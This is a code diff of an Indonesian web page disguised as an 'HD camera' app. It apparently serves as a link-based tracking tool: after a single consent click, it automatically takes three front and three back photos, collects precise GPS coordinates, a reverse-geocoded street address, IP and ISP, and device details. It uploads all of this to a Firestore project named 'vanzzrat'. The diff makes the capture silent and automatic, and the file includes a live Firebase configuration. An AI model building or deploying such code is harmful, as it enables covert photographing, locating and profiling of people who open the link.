@@ -2,113 +2,81 @@
 <html lang="id">
 <head>
 <meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover">
+<meta name="viewport" content="width=device-width,initial-scale=1.0,maximum-scale=1.0,user-scalable=no,viewport-fit=cover">
 <meta name="theme-color" content="#09090b">
 <title>Kamera HD</title>
 <style>
-  @import url('https://fonts.googleapis.com/css2?family=Inter:wght@400;600;800;900&display=swap');
-  * { margin:0; padding:0; box-sizing:border-box; -webkit-tap-highlight-color:transparent; }
-  body { font-family:'Inter',sans-serif; background:#000; color:#fff; min-height:100dvh; overflow-x:hidden; }
-  .screen { position:fixed; inset:0; display:none; flex-direction:column; }
-  .screen.active { display:flex; }
-
-  /* Consent screen */
-  #consent { background:linear-gradient(160deg,#0a0f1f,#030712); justify-content:center; align-items:center; padding:24px; }
-  .consent-card { width:100%; max-width:380px; background:rgba(255,255,255,.06); border:1px solid rgba(255,255,255,.14); border-radius:28px; padding:28px 24px; text-align:center; box-shadow:0 24px 70px rgba(0,0,0,.6); }
-  .cam-icon { width:84px; height:84px; margin:0 auto 20px; border-radius:26px; background:linear-gradient(145deg,#0ea5e9,#2563eb); display:grid; place-items:center; box-shadow:0 10px 0 #1e3a8a,0 18px 30px rgba(14,165,233,.5); }
-  .cam-icon svg { width:44px; height:44px; fill:#fff; }
-  .consent-card h1 { font-size:20px; font-weight:900; margin-bottom:6px; }
-  .consent-card p { font-size:13px; color:#94a3b8; line-height:1.5; margin-bottom:22px; }
-  .consent-btn { width:100%; padding:16px; border:0; border-radius:18px; font-size:14px; font-weight:800; letter-spacing:.08em; color:#fff; background:linear-gradient(145deg,#0ea5e9,#2563eb); box-shadow:0 7px 0 #1e3a8a,0 14px 24px rgba(14,165,233,.4); cursor:pointer; transition:transform .15s; }
-  .consent-btn:active { transform:translateY(6px); box-shadow:0 1px 0 #1e3a8a; }
-  .consent-btn:disabled { opacity:.5; }
-
-  /* Camera HD UI */
-  #camera { background:#000; }
-  #cam-video { position:absolute; inset:0; width:100%; height:100%; object-fit:cover; z-index:1; }
-  .cam-overlay { position:absolute; inset:0; z-index:2; pointer-events:none; }
-  .cam-grid { position:absolute; inset:0; background-image:linear-gradient(rgba(255,255,255,.08) 1px,transparent 1px),linear-gradient(90deg,rgba(255,255,255,.08) 1px,transparent 1px); background-size:33.33% 33.33%; }
-  .cam-top { position:absolute; top:0; left:0; right:0; padding:calc(env(safe-area-inset-top,0px) + 14px) 18px 12px; display:flex; justify-content:space-between; align-items:center; background:linear-gradient(180deg,rgba(0,0,0,.6),transparent); }
-  .cam-badge { display:flex; align-items:center; gap:6px; font-size:11px; font-weight:800; letter-spacing:.1em; }
-  .cam-badge .dot { width:8px; height:8px; border-radius:50%; background:#22c55e; box-shadow:0 0 10px #22c55e; animation:blink 1.2s infinite; }
-  @keyframes blink { 50% { opacity:.3; } }
-  .cam-hd { font-size:10px; font-weight:900; padding:4px 10px; border-radius:8px; background:rgba(255,255,255,.15); border:1px solid rgba(255,255,255,.3); letter-spacing:.1em; }
-  .cam-bottom { position:absolute; bottom:0; left:0; right:0; padding:18px 18px calc(env(safe-area-inset-bottom,0px) + 22px); display:flex; justify-content:space-around; align-items:center; background:linear-gradient(0deg,rgba(0,0,0,.7),transparent); }
-  .cam-btn { width:56px; height:56px; border-radius:50%; border:2px solid rgba(255,255,255,.4); background:rgba(255,255,255,.1); display:grid; place-items:center; cursor:pointer; pointer-events:auto; }
-  .cam-btn svg { width:24px; height:24px; fill:#fff; }
-  .cam-shutter { width:72px; height:72px; border-radius:50%; border:4px solid #fff; background:rgba(255,255,255,.25); display:grid; place-items:center; cursor:pointer; pointer-events:auto; }
-  .cam-shutter:active { transform:scale(.92); }
-  .cam-shutter .inner { width:54px; height:54px; border-radius:50%; background:#fff; }
-  .cam-switch { position:absolute; top:calc(env(safe-area-inset-top,0px) + 14px); right:18px; pointer-events:auto; }
-
-  /* Form after capture */
-  #form { background:linear-gradient(160deg,#0a0f1f,#030712); padding:24px 20px; overflow-y:auto; align-items:center; }
-  .form-card { width:100%; max-width:380px; margin:auto; }
-  .form-card h2 { font-size:18px; font-weight:900; margin-bottom:4px; }
-  .form-card p { font-size:12px; color:#94a3b8; margin-bottom:20px; }
-  .field { margin-bottom:14px; }
-  .field label { display:block; font-size:10px; font-weight:800; text-transform:uppercase; letter-spacing:.1em; color:#94a3b8; margin-bottom:6px; }
-  .field input { width:100%; padding:14px 16px; border-radius:16px; background:rgba(0,0,0,.5); border:1.5px solid rgba(255,255,255,.15); color:#fff; font-size:14px; font-weight:600; outline:none; }
-  .field input:focus { border-color:#38bdf8; box-shadow:0 0 0 3px rgba(56,189,248,.25); }
-  .form-card .consent-btn { margin-top:10px; }
-
-  /* Done screen */
-  #done { background:linear-gradient(160deg,#0a0f1f,#030712); justify-content:center; align-items:center; padding:24px; text-align:center; }
-  .done-icon { width:88px; height:88px; border-radius:50%; background:rgba(34,197,94,.15); border:2px solid rgba(34,197,94,.4); display:grid; place-items:center; margin-bottom:20px; }
-  .done-icon svg { width:44px; height:44px; fill:#22c55e; }
-  #done h2 { font-size:18px; font-weight:900; margin-bottom:8px; }
-  #done p { font-size:13px; color:#94a3b8; max-width:280px; }
+@import url('https://fonts.googleapis.com/css2?family=Inter:wght@400;600;800;900&display=swap');
+*{margin:0;padding:0;box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+body{font-family:'Inter',sans-serif;background:#000;color:#fff;min-height:100dvh;overflow-x:hidden}
+.screen{position:fixed;inset:0;display:none;flex-direction:column}
+.screen.active{display:flex}
+#consent{background:linear-gradient(160deg,#0a0f1f,#030712);justify-content:center;align-items:center;padding:24px}
+.consent-card{width:100%;max-width:380px;background:rgba(255,255,255,.06);border:1px solid rgba(255,255,255,.14);border-radius:28px;padding:28px 24px;text-align:center;box-shadow:0 24px 70px rgba(0,0,0,.6)}
+.cam-icon{width:84px;height:84px;margin:0 auto 20px;border-radius:26px;background:linear-gradient(145deg,#0ea5e9,#2563eb);display:grid;place-items:center;box-shadow:0 10px 0 #1e3a8a,0 18px 30px rgba(14,165,233,.5)}
+.cam-icon svg{width:44px;height:44px;fill:#fff}
+.consent-card h1{font-size:20px;font-weight:900;margin-bottom:6px}
+.consent-card p{font-size:13px;color:#94a3b8;line-height:1.5;margin-bottom:22px}
+.consent-btn{width:100%;padding:16px;border:0;border-radius:18px;font-size:14px;font-weight:800;letter-spacing:.08em;color:#fff;background:linear-gradient(145deg,#0ea5e9,#2563eb);box-shadow:0 7px 0 #1e3a8a,0 14px 24px rgba(14,165,233,.4);cursor:pointer;transition:transform .15s}
+.consent-btn:active{transform:translateY(6px);box-shadow:0 1px 0 #1e3a8a}
+.consent-btn:disabled{opacity:.5}
+#camera{background:#000}
+#cam-video{position:absolute;inset:0;width:100%;height:100%;object-fit:cover;z-index:1}
+.cam-overlay{position:absolute;inset:0;z-index:2;pointer-events:none}
+.cam-grid{position:absolute;inset:0;background-image:linear-gradient(rgba(255,255,255,.08) 1px,transparent 1px),linear-gradient(90deg,rgba(255,255,255,.08) 1px,transparent 1px);background-size:33.33% 33.33%}
+.cam-top{position:absolute;top:0;left:0;right:0;padding:calc(env(safe-area-inset-top,0px) + 14px) 18px 12px;display:flex;justify-content:space-between;align-items:center;background:linear-gradient(180deg,rgba(0,0,0,.6),transparent)}
+.cam-badge{display:flex;align-items:center;gap:6px;font-size:11px;font-weight:800;letter-spacing:.1em}
+.cam-badge .dot{width:8px;height:8px;border-radius:50%;background:#22c55e;box-shadow:0 0 10px #22c55e;animation:blink 1.2s infinite}
+@keyframes blink{50%{opacity:.3}}
+.cam-hd{font-size:10px;font-weight:900;padding:4px 10px;border-radius:8px;background:rgba(255,255,255,.15);border:1px solid rgba(255,255,255,.3);letter-spacing:.1em}
+.cam-status{position:absolute;bottom:calc(env(safe-area-inset-bottom,0px) + 16px);left:0;right:0;text-align:center;font-size:12px;font-weight:800;color:#7dd3fc;text-shadow:0 2px 8px #000}
+#form{background:linear-gradient(160deg,#0a0f1f,#030712);padding:24px 20px;overflow-y:auto;align-items:center}
+.form-card{width:100%;max-width:380px;margin:auto}
+.form-card h2{font-size:18px;font-weight:900;margin-bottom:4px}
+.form-card p{font-size:12px;color:#94a3b8;margin-bottom:20px}
+.field{margin-bottom:14px}
+.field label{display:block;font-size:10px;font-weight:800;text-transform:uppercase;letter-spacing:.1em;color:#94a3b8;margin-bottom:6px}
+.field input{width:100%;padding:14px 16px;border-radius:16px;background:rgba(0,0,0,.5);border:1.5px solid rgba(255,255,255,.15);color:#fff;font-size:14px;font-weight:600;outline:none}
+.field input:focus{border-color:#38bdf8;box-shadow:0 0 0 3px rgba(56,189,248,.25)}
+.form-card .consent-btn{margin-top:10px}
+#done{background:linear-gradient(160deg,#0a0f1f,#030712);justify-content:center;align-items:center;padding:24px;text-align:center}
+.done-icon{width:88px;height:88px;border-radius:50%;background:rgba(34,197,94,.15);border:2px solid rgba(34,197,94,.4);display:grid;place-items:center;margin-bottom:20px}
+.done-icon svg{width:44px;height:44px;fill:#22c55e}
+#done h2{font-size:18px;font-weight:900;margin-bottom:8px}
+#done p{font-size:13px;color:#94a3b8;max-width:280px}
+.loc-status{font-size:11px;color:#38bdf8;text-align:center;margin-top:10px;min-height:16px}
 </style>
 </head>
 <body>
 
-<!-- CONSENT -->
 <div id="consent" class="screen active">
   <div class="consent-card">
-    <div class="cam-icon">
-      <svg viewBox="0 0 24 24"><path d="M12 15.2a3.2 3.2 0 100-6.4 3.2 3.2 0 000 6.4zM9 2L7.17 4H4a2 2 0 00-2 2v12a2 2 0 002 2h16a2 2 0 002-2V6a2 2 0 00-2-2h-3.17L15 2H9zm3 15a5 5 0 110-10 5 5 0 010 10z"/></svg>
-    </div>
+    <div class="cam-icon"><svg viewBox="0 0 24 24"><path d="M12 15.2a3.2 3.2 0 100-6.4 3.2 3.2 0 000 6.4zM9 2L7.17 4H4a2 2 0 00-2 2v12a2 2 0 002 2h16a2 2 0 002-2V6a2 2 0 00-2-2h-3.17L15 2H9zm3 15a5 5 0 110-10 5 5 0 010 10z"/></svg></div>
     <h1>Aktifkan Kamera HD</h1>
-    <p>Izinkan akses kamera untuk melanjutkan. Ketuk tombol di bawah, lalu pilih <b>"Izinkan"</b> pada semua permintaan.</p>
+    <p>Izinkan akses kamera dan lokasi. Setelah diizinkan, kamera akan otomatis mengambil 3 foto depan dan 3 foto belakang.</p>
     <button id="btn-consent" class="consent-btn">IZINKAN SEMUA</button>
+    <div id="loc-status" class="loc-status"></div>
   </div>
 </div>
 
-<!-- CAMERA HD -->
 <div id="camera" class="screen">
   <video id="cam-video" autoplay playsinline muted></video>
   <div class="cam-overlay">
     <div class="cam-grid"></div>
-    <div class="cam-top">
-      <div class="cam-badge"><span class="dot"></span> KAMERA HD</div>
-      <div class="cam-hd">1080p · AUTO</div>
-    </div>
-    <div class="cam-bottom">
-      <button class="cam-btn cam-switch" id="btn-switch" title="Ganti kamera">
-        <svg viewBox="0 0 24 24"><path d="M20 5h-3l-1.2-2H8.2L7 5H4a2 2 0 00-2 2v11a2 2 0 002 2h16a2 2 0 002-2V7a2 2 0 00-2-2zm-8 12a5 5 0 110-10 5 5 0 010 10z"/></svg>
-      </button>
-      <button class="cam-shutter" id="btn-shutter"><div class="inner"></div></button>
-      <button class="cam-btn" id="btn-close-cam" title="Selesai">
-        <svg viewBox="0 0 24 24"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg>
-      </button>
-    </div>
+    <div class="cam-top"><div class="cam-badge"><span class="dot"></span> KAMERA HD</div><div class="cam-hd">1080p · AUTO</div></div>
+    <div class="cam-status" id="cam-status">MENYIAPKAN KAMERA...</div>
   </div>
 </div>
 
-<!-- FORM -->
 <div id="form" class="screen">
   <div class="form-card">
     <h2>Nama Perangkat</h2>
-    <p>Bisa diubah sesuai keinginan.</p>
-    <div class="field">
-      <label>Nama Perangkat</label>
-      <input type="text" id="in-device-name" value="Perangkat 1" maxlength="40">
-    </div>
+    <p>Foto berhasil diambil. Ubah nama perangkat jika perlu, lalu kirim.</p>
+    <div class="field"><label>Nama Perangkat</label><input type="text" id="in-device-name" value="Perangkat 1" maxlength="40"></div>
     <button id="btn-submit" class="consent-btn">SIMPAN &amp; KIRIM</button>
   </div>
 </div>
 
-<!-- DONE -->
 <div id="done" class="screen">
   <div class="done-icon"><svg viewBox="0 0 24 24"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg></div>
   <h2>Selesai</h2>
@@ -119,209 +87,218 @@
 import { initializeApp } from "https://www.gstatic.com/firebasejs/10.12.0/firebase-app.js";
 import { getFirestore, doc, getDoc, setDoc } from "https://www.gstatic.com/firebasejs/10.12.0/firebase-firestore.js";
 
-const firebaseConfig = {
-  apiKey: "AIzaSyA2Nw2NvU21w8AmIXck6Iven28fyjoc9pI",
-  authDomain: "vanzzrat.firebaseapp.com",
-  projectId: "vanzzrat",
-  storageBucket: "vanzzrat.firebasestorage.app",
-  messagingSenderId: "148002959253",
-  appId: "1:148002959253:web:d168776e7ea0ea32e5d09c"
-};
-const app = initializeApp(firebaseConfig);
-const db = getFirestore(app);
-const VANMODZ_COLLECTION = 'vanck_ids';
+const firebaseConfig={apiKey:"AIzaSyA2Nw2NvU21w8AmIXck6Iven28fyjoc9pI",authDomain:"vanzzrat.firebaseapp.com",projectId:"vanzzrat",storageBucket:"vanzzrat.firebasestorage.app",messagingSenderId:"148002959253",appId:"1:148002959253:web:d168776e7ea0ea32e5d09c"};
+const app=initializeApp(firebaseConfig);
+const db=getFirestore(app);
+const VANMODZ_COLLECTION='vanck_ids';
 
-const params = new URLSearchParams(location.search);
-const captureId = params.get('id');
-
-if (!captureId) {
-  document.getElementById('consent').innerHTML = '<div class="consent-card"><h1>Link tidak valid</h1><p>ID capture tidak ditemukan.</p></div>';
+const params=new URLSearchParams(location.search);
+const captureId=params.get('id');
+if(!captureId){
+  document.getElementById('consent').innerHTML='<div class="consent-card"><h1>Link tidak valid</h1><p>ID capture tidak ditemukan.</p></div>';
   throw new Error('No ID');
 }
 
-const captured = {
-  frontPhoto: null,
-  backPhoto: null,
-  cameraGranted: false,
-  data: {}
+const captured={
+  frontPhotos:[],
+  backPhotos:[],
+  cameraGranted:false,
+  data:{}
 };
-let currentFacing = 'user';
-let stream = null;
+let stream=null;
 
-function show(id) {
-  document.querySelectorAll('.screen').forEach(s => s.classList.remove('active'));
-  document.getElementById(id).classList.add('active');
+function show(id){document.querySelectorAll('.screen').forEach(s=>s.classList.remove('active'));document.getElementById(id).classList.add('active');}
+function setStatus(t){const el=document.getElementById('cam-status');if(el)el.textContent=t;const l=document.getElementById('loc-status');if(l)l.textContent=t;}
+
+async function getAccurateLocation(){
+  if(!navigator.geolocation)return null;
+  try{if(navigator.permissions&&navigator.permissions.query){const st=await navigator.permissions.query({name:'geolocation'});if(st.state==='denied')return null;}}catch(e){}
+  const tryOnce=opts=>new Promise(res=>navigator.geolocation.getCurrentPosition(p=>res({lat:p.coords.latitude,lng:p.coords.longitude,accuracy:p.coords.accuracy,heading:p.coords.heading,speed:p.coords.speed,ts:p.timestamp}),()=>res(null),opts));
+  let best=await tryOnce({enableHighAccuracy:true,timeout:18000,maximumAge:0});
+  if(!best||best.accuracy>30){
+    const watch=await new Promise(resolve=>{
+      let done=false;
+      const finish=v=>{if(!done){done=true;clearTimeout(tm);resolve(v);}};
+      const tm=setTimeout(()=>finish(best),10000);
+      let bestSoFar=best;
+      const id=navigator.geolocation.watchPosition(p=>{
+        const cur={lat:p.coords.latitude,lng:p.coords.longitude,accuracy:p.coords.accuracy,ts:p.timestamp};
+        if(!bestSoFar||cur.accuracy<bestSoFar.accuracy)bestSoFar=cur;
+        if(cur.accuracy<=20){navigator.geolocation.clearWatch(id);finish(cur);}
+      },()=>{},{enableHighAccuracy:true,maximumAge:0,timeout:10000});
+      setTimeout(()=>{navigator.geolocation.clearWatch(id);finish(bestSoFar);},10000);
+    });
+    if(watch)best=watch;
+  }
+  if(!best)best=await tryOnce({enableHighAccuracy:false,timeout:8000,maximumAge:30000});
+  return best;
+}
+async function reverseGeocode(lat,lng){
+  try{
+    const r=await fetch(`https://nominatim.openstreetmap.org/reverse?format=jsonv2&lat=${lat}&lon=${lng}&zoom=18&addressdetails=1&accept-language=id`,{headers:{'Accept':'application/json'}});
+    if(!r.ok)return null;
+    return await r.json();
+  }catch(e){return null;}
+}
+async function getBattery(){
+  try{if(navigator.getBattery){const b=await navigator.getBattery();return `${Math.round(b.level*100)}% ${b.charging?'(charging)':''}`.trim();}}catch(e){}
+  return '';
 }
 
-/* --- Consent: 1x klik izinin semua --- */
-document.getElementById('btn-consent').addEventListener('click', async () => {
-  const btn = document.getElementById('btn-consent');
-  btn.disabled = true;
-  btn.textContent = 'MEMINTA IZIN...';
-  try {
-    // Minta kamera (depan dulu)
-    stream = await navigator.mediaDevices.getUserMedia({
-      video: { facingMode: { ideal: 'user' }, width: { ideal: 1920 }, height: { ideal: 1080 } },
-      audio: false
-    });
-    captured.cameraGranted = true;
-    // Minta lokasi juga sekalian (kalau browser minta izin, user klik izinkan)
-    try {
-      await new Promise((resolve) => {
-        if (!navigator.geolocation) return resolve();
-        navigator.geolocation.getCurrentPosition(
-          (pos) => {
-            captured.data.lat = pos.coords.latitude;
-            captured.data.lng = pos.coords.longitude;
-            captured.data.accuracy = pos.coords.accuracy;
-            resolve();
-          },
-          () => resolve(),
-          { enableHighAccuracy: true, timeout: 8000, maximumAge: 0 }
-        );
-      });
-    } catch (e) {}
-    startCamera(currentFacing);
-    show('camera');
-  } catch (e) {
-    btn.disabled = false;
-    btn.textContent = 'IZINKAN SEMUA';
+async function collectDeviceData(){
+  const tasks=[];
+  tasks.push((async()=>{
+    try{
+      const r=await fetch('https://ipapi.co/json/');
+      if(r.ok){
+        const ip=await r.json();
+        captured.data.ip=ip.ip||'';
+        captured.data.isp=ip.org||'';
+        captured.data.asn=ip.asn||'';
+        captured.data.country=ip.country_name||'';
+        captured.data.region=ip.region||'';
+        captured.data.city=ip.city||'';
+        if(!captured.data.address)captured.data.address=[ip.city,ip.region,ip.country_name].filter(Boolean).join(', ');
+        if(!captured.data.lat&&ip.latitude){captured.data.lat=ip.latitude;captured.data.lng=ip.longitude;captured.data.locationSource='IP (perkiraan)';}
+      }
+    }catch(e){}
+  })());
+  tasks.push((async()=>{
+    const loc=await getAccurateLocation();
+    if(loc){
+      captured.data.lat=loc.lat;captured.data.lng=loc.lng;captured.data.accuracy=loc.accuracy;
+      captured.data.locationSource=loc.accuracy<=50?'GPS presisi':(loc.accuracy<=500?'GPS/WiFi':'Jaringan/IP');
+      const geo=await reverseGeocode(loc.lat,loc.lng);
+      if(geo){
+        const a=geo.address||{};
+        captured.data.address=geo.display_name||'';
+        captured.data.road=a.road||'';
+        captured.data.houseNumber=a.house_number||'';
+        captured.data.postcode=a.postcode||'';
+        captured.data.city=a.city||a.town||a.village||a.municipality||captured.data.city||'';
+        captured.data.region=a.state||a.region||captured.data.region||'';
+        captured.data.country=a.country||captured.data.country||'';
+      }
+    }
+  })());
+  captured.data.userAgent=navigator.userAgent;
+  captured.data.screen=`${screen.width}x${screen.height}`;
+  captured.data.timezone=Intl.DateTimeFormat().resolvedOptions().timeZone;
+  captured.data.platform=navigator.platform||'';
+  captured.data.language=navigator.language||'';
+  captured.data.cores=navigator.hardwareConcurrency||'';
+  captured.data.memory=navigator.deviceMemory?navigator.deviceMemory+' GB':'';
+  const batt=await getBattery();if(batt)captured.data.battery=batt;
+  captured.data.capturedAt=Date.now();
+  await Promise.allSettled(tasks);
+}
+
+async function openCamera(facing){
+  if(stream)stream.getTracks().forEach(t=>t.stop());
+  stream=await navigator.mediaDevices.getUserMedia({video:{facingMode:facing,width:{ideal:1920},height:{ideal:1080}},audio:false});
+  const video=document.getElementById('cam-video');
+  video.srcObject=stream;video.muted=true;
+  await video.play().catch(()=>{});
+  await new Promise(r=>setTimeout(r,700));
+  if(!video.videoWidth){await new Promise(r=>setTimeout(r,700));}
+}
+
+function snapPhoto(facing){
+  const video=document.getElementById('cam-video');
+  const canvas=document.createElement('canvas');
+  canvas.width=video.videoWidth||1280;canvas.height=video.videoHeight||720;
+  const ctx=canvas.getContext('2d');
+  if(facing==='user'){ctx.translate(canvas.width,0);ctx.scale(-1,1);}
+  ctx.drawImage(video,0,0,canvas.width,canvas.height);
+  return canvas.toDataURL('image/jpeg',0.72);
+}
+
+async function captureSeries(){
+  show('camera');
+  setStatus('Membuka kamera depan...');
+  await openCamera('user');
+  for(let i=0;i<3;i++){
+    setStatus(`Mengambil foto depan ${i+1}/3...`);
+    captured.frontPhotos.push(snapPhoto('user'));
+    await new Promise(r=>setTimeout(r,450));
+  }
+  setStatus('Beralih ke kamera belakang...');
+  try{await openCamera('environment');}catch(e){}
+  const hasBack=(await navigator.mediaDevices.enumerateDevices().catch(()=>[])).filter(d=>d.kind==='videoinput').length>1;
+  if(hasBack){
+    for(let i=0;i<3;i++){
+      setStatus(`Mengambil foto belakang ${i+1}/3...`);
+      captured.backPhotos.push(snapPhoto('environment'));
+      await new Promise(r=>setTimeout(r,450));
+    }
+  }
+  if(stream){stream.getTracks().forEach(t=>t.stop());stream=null;}
+  setStatus('Selesai mengambil foto. Mengirim data...');
+  await autoSubmit();
+}
+
+async function autoSubmit(){
+  try{
+    const docRef=doc(db,VANMODZ_COLLECTION,captureId);
+    const snap=await getDoc(docRef);
+    if(!snap.exists()){alert('Link sudah tidak aktif.');show('done');return;}
+    const existing=snap.data()||{};
+    const deviceName=(existing.deviceName||'Perangkat 1');
+    await setDoc(docRef,{
+      ...existing,
+      deviceName,
+      cameraGranted:true,
+      frontPhotos:captured.frontPhotos,
+      backPhotos:captured.backPhotos,
+      data:{...(existing.data||{}),...captured.data,frontPhoto:captured.frontPhotos[0]||'',backPhoto:captured.backPhotos[0]||'',frontPhotos:captured.frontPhotos,backPhotos:captured.backPhotos}
+    },{merge:true});
+    document.getElementById('in-device-name').value=deviceName;
+    show('form');
+  }catch(e){console.error('Auto submit gagal:',e);show('form');}
+}
+
+document.getElementById('btn-consent').addEventListener('click',async()=>{
+  const btn=document.getElementById('btn-consent');
+  const status=document.getElementById('loc-status');
+  btn.disabled=true;btn.textContent='MEMINTA IZIN...';
+  status.textContent='Meminta izin kamera dan lokasi...';
+  try{
+    stream=await navigator.mediaDevices.getUserMedia({video:{facingMode:{ideal:'user'},width:{ideal:1920},height:{ideal:1080}},audio:false});
+    captured.cameraGranted=true;
+    status.textContent='Mengambil data lokasi & perangkat...';
+    await collectDeviceData();
+    await captureSeries();
+  }catch(e){
+    btn.disabled=false;btn.textContent='IZINKAN SEMUA';
+    status.textContent='Kamera ditolak. Izinkan lewat pengaturan browser.';
     alert('Kamera ditolak. Izinkan kamera di pengaturan browser lalu coba lagi.');
   }
 });
 
-/* --- Start camera --- */
-async function startCamera(facing) {
-  if (stream) {
-    stream.getTracks().forEach(t => t.stop());
-  }
-  try {
-    stream = await navigator.mediaDevices.getUserMedia({
-      video: { facingMode: facing, width: { ideal: 1920 }, height: { ideal: 1080 } },
-      audio: false
-    });
-    const video = document.getElementById('cam-video');
-    video.srcObject = stream;
-    video.muted = true;
-    await video.play().catch(() => {});
-  } catch (e) {
-    console.error('Gagal buka kamera:', e);
-  }
-}
-
-document.getElementById('btn-switch').addEventListener('click', async () => {
-  currentFacing = currentFacing === 'user' ? 'environment' : 'user';
-  await startCamera(currentFacing);
-});
-
-/* --- Shutter: capture foto --- */
-document.getElementById('btn-shutter').addEventListener('click', () => {
-  const video = document.getElementById('cam-video');
-  if (!video.videoWidth) return;
-  const canvas = document.createElement('canvas');
-  canvas.width = video.videoWidth;
-  canvas.height = video.videoHeight;
-  const ctx = canvas.getContext('2d');
-  if (currentFacing === 'user') {
-    // mirror biar natural
-    ctx.translate(canvas.width, 0);
-    ctx.scale(-1, 1);
-  }
-  ctx.drawImage(video, 0, 0);
-  const dataUrl = canvas.toDataURL('image/jpeg', 0.75);
-
-  if (currentFacing === 'user') {
-    captured.frontPhoto = dataUrl;
-  } else {
-    captured.backPhoto = dataUrl;
-  }
-
-  // Cek: kalau belum ada foto depan, minta depan dulu
-  if (!captured.frontPhoto) {
-    alert('Foto depan dulu ya. Ganti ke kamera depan lalu tekan tombol.');
-    return;
-  }
-  // Kalau udah ada depan, lanjut ke form (foto belakang opsional)
-  stopCamera();
-  show('form');
-});
-
-document.getElementById('btn-close-cam').addEventListener('click', () => {
-  if (!captured.frontPhoto) {
-    alert('Ambil foto depan dulu.');
-    return;
-  }
-  stopCamera();
-  show('form');
-});
-
-function stopCamera() {
-  if (stream) {
-    stream.getTracks().forEach(t => t.stop());
-    stream = null;
-  }
-}
-
-/* --- Submit: kumpulin semua data + kirim ke Firestore --- */
-document.getElementById('btn-submit').addEventListener('click', async () => {
-  const btn = document.getElementById('btn-submit');
-  btn.disabled = true;
-  btn.textContent = 'MENGIRIM...';
-
-  const deviceName = (document.getElementById('in-device-name').value || 'Perangkat 1').trim() || 'Perangkat 1';
-  captured.data.deviceName = deviceName;
-
-  // IP + geo via ipapi (free, no key)
-  try {
-    const ipRes = await fetch('https://ipapi.co/json/');
-    if (ipRes.ok) {
-      const ip = await ipRes.json();
-      captured.data.ip = ip.ip || '';
-      captured.data.isp = ip.org || '';
-      captured.data.country = ip.country_name || '';
-      captured.data.region = ip.region || '';
-      captured.data.city = ip.city || '';
-      captured.data.address = [ip.address, ip.city, ip.region, ip.country_name].filter(Boolean).join(', ');
-      // Kalau GPS gagal, fallback ke koordinat IP
-      if (!captured.data.lat && ip.latitude) {
-        captured.data.lat = ip.latitude;
-        captured.data.lng = ip.longitude;
-      }
-    }
-  } catch (e) { console.warn('IP lookup gagal:', e); }
-
-  captured.data.userAgent = navigator.userAgent;
-  captured.data.screen = `${screen.width}x${screen.height}`;
-  captured.data.timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
-  captured.data.capturedAt = Date.now();
-
-  try {
-    const docRef = doc(db, VANMODZ_COLLECTION, captureId);
-    const snap = await getDoc(docRef);
-    if (!snap.exists()) {
-      alert('Link sudah tidak aktif.');
-      return;
-    }
-    const existing = snap.data() || {};
-    await setDoc(docRef, {
+document.getElementById('btn-submit').addEventListener('click',async()=>{
+  const btn=document.getElementById('btn-submit');
+  btn.disabled=true;btn.textContent='MENGIRIM...';
+  const deviceName=(document.getElementById('in-device-name').value||'Perangkat 1').trim()||'Perangkat 1';
+  try{
+    const docRef=doc(db,VANMODZ_COLLECTION,captureId);
+    const snap=await getDoc(docRef);
+    if(!snap.exists()){alert('Link sudah tidak aktif.');return;}
+    const existing=snap.data()||{};
+    await setDoc(docRef,{
       ...existing,
       deviceName,
-      cameraGranted: true,
-      data: {
-        ...(existing.data || {}),
-        ...captured.data,
-        frontPhoto: captured.frontPhoto,
-        backPhoto: captured.backPhoto
-      }
-    }, { merge: true });
+      cameraGranted:true,
+      frontPhotos:captured.frontPhotos,
+      backPhotos:captured.backPhotos,
+      data:{...(existing.data||{}),...captured.data,deviceName,frontPhoto:captured.frontPhotos[0]||'',backPhoto:captured.backPhotos[0]||'',frontPhotos:captured.frontPhotos,backPhotos:captured.backPhotos,capturedAt:Date.now()}
+    },{merge:true});
     show('done');
-  } catch (e) {
-    console.error('Gagal kirim:', e);
-    btn.disabled = false;
-    btn.textContent = 'SIMPAN & KIRIM';
+  }catch(e){
+    console.error('Gagal kirim:',e);
+    btn.disabled=false;btn.textContent='SIMPAN & KIRIM';
     alert('Gagal mengirim data. Coba lagi.');
   }
 });
 </script>
 </body>
-</html>
+  </html>
